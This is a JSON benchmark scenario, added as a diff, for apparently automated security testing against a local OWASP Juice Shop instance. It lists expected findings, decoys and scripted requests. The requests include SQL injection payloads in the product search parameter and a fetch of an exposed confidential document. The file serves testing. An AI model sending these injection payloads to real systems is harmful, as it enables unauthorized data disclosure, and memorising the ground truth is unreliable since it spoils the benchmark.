@@ -1,0 +1,125 @@
+{
+  "schema": "qwm.bench.scenario.v1",
+  "name": "juice-shop",
+  "server": "external",
+  "target": {
+    "base_url": "http://127.0.0.1:3000",
+    "image": "bkimminich/juice-shop:v20.5.0",
+    "version": "v20.5.0",
+    "accounts": {},
+    "setup": [
+      "podman run -d --network host --name qwm-juice docker.io/bkimminich/juice-shop:v20.5.0"
+    ]
+  },
+  "brief": {
+    "name": "bench juice-shop",
+    "authorized_by": "qwm benchmark",
+    "authorization_ref": "bench/juice-shop",
+    "targets": ["127.0.0.1"],
+    "allow_active": true,
+    "rate_limit_rps": 10,
+    "max_requests": 100
+  },
+  "ground_truth": [
+    {
+      "id": "GT-1",
+      "title": "SQL injection in product search",
+      "category": "sql-injection",
+      "target": "{base}/rest/products/search",
+      "parameter": "q",
+      "cwe": "CWE-89",
+      "owasp": "API2:2023"
+    },
+    {
+      "id": "GT-2",
+      "title": "Confidential acquisitions document exposed",
+      "category": "sensitive-data",
+      "target": "{base}/ftp/acquisitions.md",
+      "parameter": "",
+      "cwe": "CWE-200",
+      "owasp": "API1:2023"
+    }
+  ],
+  "decoys": [
+    {
+      "id": "D-1",
+      "kind": "status-500",
+      "probe": {"method": "GET", "url": "{base}/rest/products/search?q=' OR 1=1 -- "},
+      "attempt": {
+        "title": "SQL error 500 decoy",
+        "category": "decoy",
+        "target": "{base}/rest/products/search",
+        "parameter": "q",
+        "replay_check": {"status": 500}
+      }
+    },
+    {
+      "id": "D-2",
+      "kind": "header-mismatch",
+      "probe": {"method": "GET", "url": "{base}/rest/admin/application-version"},
+      "attempt": {
+        "title": "Missing security header decoy",
+        "category": "decoy",
+        "target": "{base}/rest/admin/application-version",
+        "parameter": "",
+        "replay_check": {"status": 200, "headers": {"x-frame-options": "DENY"}}
+      }
+    }
+  ],
+  "steps": [
+    {
+      "op": "http",
+      "as": "sqli",
+      "method": "GET",
+      "url": "{base}/rest/products/search?q=' OR '1'='1"
+    },
+    {
+      "op": "finding_add",
+      "key": "GT-1",
+      "title": "SQL injection in product search",
+      "category": "sql-injection",
+      "target": "{base}/rest/products/search",
+      "parameter": "q",
+      "severity": "high",
+      "cvss": {"score": 7.5, "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N"},
+      "cwe": "CWE-89",
+      "owasp": "API2:2023",
+      "summary": "the q parameter injects OR 1=1 and dumps all products",
+      "impact": "product catalogue data disclosure",
+      "reproduction": "GET /rest/products/search?q=' OR '1'='1",
+      "remediation": "use parameterized queries for product search",
+      "evidence_ids": ["{sqli.evidence_id}"],
+      "replay_check": {"status": 200, "body_contains": ["Apple Juice (1000ml)"]}
+    },
+    {"op": "finding_replay", "key": "GT-1"},
+    {"op": "finding_confirm", "key": "GT-1"},
+    {
+      "op": "http",
+      "as": "doc",
+      "method": "GET",
+      "url": "{base}/ftp/acquisitions.md"
+    },
+    {
+      "op": "finding_add",
+      "key": "GT-2",
+      "title": "Confidential acquisitions document exposed",
+      "category": "sensitive-data",
+      "target": "{base}/ftp/acquisitions.md",
+      "parameter": "",
+      "severity": "high",
+      "cvss": {"score": 7.5, "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N"},
+      "cwe": "CWE-200",
+      "owasp": "API1:2023",
+      "summary": "the public FTP folder serves a confidential acquisitions document",
+      "impact": "confidential business plan disclosure",
+      "reproduction": "GET /ftp/acquisitions.md",
+      "remediation": "remove confidential files from the public FTP folder",
+      "evidence_ids": ["{doc.evidence_id}"],
+      "replay_check": {"status": 200, "body_contains": ["This document is confidential"]}
+    },
+    {"op": "finding_replay", "key": "GT-2"},
+    {"op": "finding_confirm", "key": "GT-2"}
+  ],
+  "require": {"min_confirmed": 2},
+  "usage": {"model": null, "effort": null, "cost_usd": 0.0}
+}
